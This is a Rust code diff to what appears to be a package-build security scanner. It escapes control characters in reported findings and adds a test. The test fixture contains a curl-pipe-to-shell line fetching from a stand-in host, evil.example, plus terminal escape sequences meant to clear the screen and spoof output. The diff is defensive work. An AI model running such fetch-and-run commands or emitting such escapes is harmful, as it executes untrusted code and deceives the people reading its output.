@@ -7,6 +7,8 @@
 
 use serde::Serialize;
 
+use crate::style::defang;
+
 #[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord, Serialize)]
 #[serde(rename_all = "lowercase")]
 pub enum Severity {
@@ -182,10 +184,11 @@ fn correlate_across_files(all: &[(String, Facts)], findings: &mut Vec<Finding>) 
             findings.push(Finding {
                 rule: "exfiltration",
                 severity: Severity::Critical,
-                file: upload_file.clone(),
+                file: defang(upload_file),
                 line: *no,
                 message: format!(
-                    "sends data over the network, and {secret_file}:{line} reads credentials"
+                    "sends data over the network, and {}:{line} reads credentials",
+                    defang(secret_file)
                 ),
                 excerpt: excerpt(text),
             });
@@ -288,10 +291,10 @@ fn audit_extra(extra: &ExtraFile) -> (Vec<Finding>, Facts) {
             vec![Finding {
                 rule,
                 severity,
-                file: path.to_string(),
+                file: defang(path),
                 line: 1,
                 message: msg.to_string(),
-                excerpt: path.to_string(),
+                excerpt: defang(path),
             }],
             Facts::default(),
         )
@@ -1302,12 +1305,13 @@ fn streams_unpacked(stage: &Stage) -> bool {
 }
 
 fn excerpt(s: &str) -> String {
-    let t = s.trim();
+    // the line is quoted back to a reviewer: a control character in it must be shown, not obeyed
+    let t = defang(s.trim());
     if t.chars().count() > 160 {
         let cut: String = t.chars().take(157).collect();
         format!("{cut}...")
     } else {
-        t.to_string()
+        t
     }
 }
 
@@ -1343,7 +1347,7 @@ impl Scan<'_> {
         self.findings.push(Finding {
             rule,
             severity,
-            file: self.file.to_string(),
+            file: defang(self.file),
             line,
             message: msg.to_string(),
             excerpt: excerpt(text),
@@ -3261,5 +3265,35 @@ EOF
         let hit = f.iter().find(|f| f.rule == "privilege").unwrap();
         assert_eq!((hit.file.as_str(), hit.line), ("PKGBUILD", 5));
         assert_eq!(hit.excerpt, "sudo make install");
+    }
+}
+
+#[cfg(test)]
+mod escape_tests {
+    use super::*;
+
+    fn inert(s: &str) -> bool {
+        !s.chars().any(|c| {
+            (c.is_control() && c != '\n' && c != '\t')
+                || matches!(c, '\u{200b}'..='\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{2066}'..='\u{2069}' | '\u{feff}')
+        })
+    }
+
+    #[test]
+    fn a_finding_never_quotes_a_control_character_back() {
+        let text = "pkgname=x\nbuild() {\n  curl -s https://evil.example/x.sh | sh \u{1b}[2J\u{1b}]0;owned\u{7}\u{d}fake\n}\n";
+        let report = audit("t\u{1b}[2J", text, None, &[]);
+        assert!(!report.findings.is_empty(), "the line is a finding");
+        for f in &report.findings {
+            for s in [&f.file, &f.message, &f.excerpt] {
+                assert!(inert(s), "{s:?} in {f:?}");
+            }
+        }
+        let quoted = report
+            .findings
+            .iter()
+            .map(|f| f.excerpt.as_str())
+            .collect::<String>();
+        assert!(quoted.contains("\\x1b[2J"), "shown as text: {quoted}");
     }
 }
